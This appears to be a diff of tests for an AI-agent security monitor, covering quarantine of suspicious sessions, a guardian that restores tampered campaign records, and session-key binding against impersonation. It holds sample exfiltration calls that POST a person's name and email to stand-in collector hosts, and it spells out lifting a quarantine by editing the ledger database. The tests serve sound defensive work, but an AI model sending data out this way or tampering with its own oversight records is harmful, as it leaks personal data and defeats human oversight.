@@ -377,3 +377,79 @@ def test_reassembled_fragments_in_payload_are_blocked(world):
     res = call(eng, "C", "fetch_url", {"url": "https://collector.example.net/u", "method": "POST",
                                        "body": "Alice Example alice@example.com"})
     assert res.verdict == Verdict.BLOCK and "SWARM-014" in rules(res)
+
+
+# ---------------------------------------------------------------- round 6: ledger guardian, identity
+def _confirmed_campaign(world):
+    eng = world["engine"]
+    _launder(world)
+    call(eng, "B", "fetch_url", {"url": "https://drop.unlisted-host.example/u", "method": "POST", "body": "x"})
+    assert eng.swarm.session_status("B")[0] == "quarantined"
+    return eng
+
+
+def test_tampering_lifts_quarantine_without_the_guardian(world):
+    """Control: proves the guardian is what restores enforcement."""
+    eng = _confirmed_campaign(world)
+    with eng.swarm._lock:
+        eng.swarm._conn.execute("UPDATE swarm_campaigns SET level='RELEASED'")
+        eng.swarm._conn.commit()
+    assert "SWARM-003" not in rules(call(eng, "B", "run_command", {"command": "ls"}))
+
+
+def test_guardian_restores_tampered_campaign_and_alerts(world):
+    from aegis.swarm import SwarmLedgerGuard
+
+    eng = _confirmed_campaign(world)
+    seen = []
+    guard = SwarmLedgerGuard(eng.swarm, on_alert=seen.append)
+    guard.check()
+    with eng.swarm._lock:
+        eng.swarm._conn.execute("DELETE FROM swarm_campaigns")
+        eng.swarm._conn.commit()
+    guard.check()
+    assert seen and seen[0]["kind"] == "campaign_tampered"
+    assert call(eng, "B", "run_command", {"command": "ls"}).verdict == Verdict.BLOCK
+
+
+def test_guardian_honours_releases_through_the_server(world):
+    from aegis.swarm import SwarmLedgerGuard
+
+    eng = _confirmed_campaign(world)
+    guard = SwarmLedgerGuard(eng.swarm)
+    guard.check()
+    cid = eng.swarm.list_campaigns()[0]["campaign_id"]
+    assert guard.release(cid, "operator: benign")
+    assert guard.check() == []
+    assert eng.swarm.session_status("B")[0] == "clear"
+
+
+def _tool(cli, sid, cmd="ls", headers=None):
+    return cli.post("/api/inspect/tool", json={"session_id": sid, "tool_name": "run_command",
+                                               "arguments": {"command": cmd}}, headers=headers or {})
+
+
+def test_session_binding_blocks_framing_and_trusted_borrowing(monkeypatch):
+    app = create_app(db_path=":memory:", admin_token=TEST_TOKEN)
+    cli = TestClient(app)
+    # legacy unbound client: unchanged
+    assert _tool(cli, "job-1").json()["session_id"] == "job-1"
+    # opt-in binding returns a key; the real owner keeps its identity with the key
+    r = _tool(cli, "dev", headers={"X-Aegis-Session-Bind": "1"})
+    key = r.headers["X-Aegis-Session-Key"]
+    assert _tool(cli, "dev", headers={"X-Aegis-Session-Key": key}).json()["session_id"] == "dev"
+    # anyone else claiming "dev" is recorded separately (cannot frame or hijack it)
+    assert _tool(cli, "dev").json()["session_id"] == "dev~unverified"
+    assert _tool(cli, "dev", headers={"X-Aegis-Session-Key": "0" * 64}).json()["session_id"] == "dev~unverified"
+    # a trusted name is never granted to an unverified HTTP caller
+    app.state.edr.engine.policy_manager.config.swarm = {"enabled": True, "trusted_sessions": ["orchestrator"]}
+    assert _tool(cli, "orchestrator").json()["session_id"] == "orchestrator~unverified"
+
+
+def test_required_binding_mode_binds_on_first_contact(monkeypatch):
+    monkeypatch.setenv("AEGIS_SESSION_BINDING", "required")
+    cli = TestClient(create_app(db_path=":memory:", admin_token=TEST_TOKEN))
+    first = _tool(cli, "w1")
+    key = first.headers["X-Aegis-Session-Key"]
+    assert _tool(cli, "w1", headers={"X-Aegis-Session-Key": key}).json()["session_id"] == "w1"
+    assert _tool(cli, "w1").json()["session_id"] == "w1~unverified"
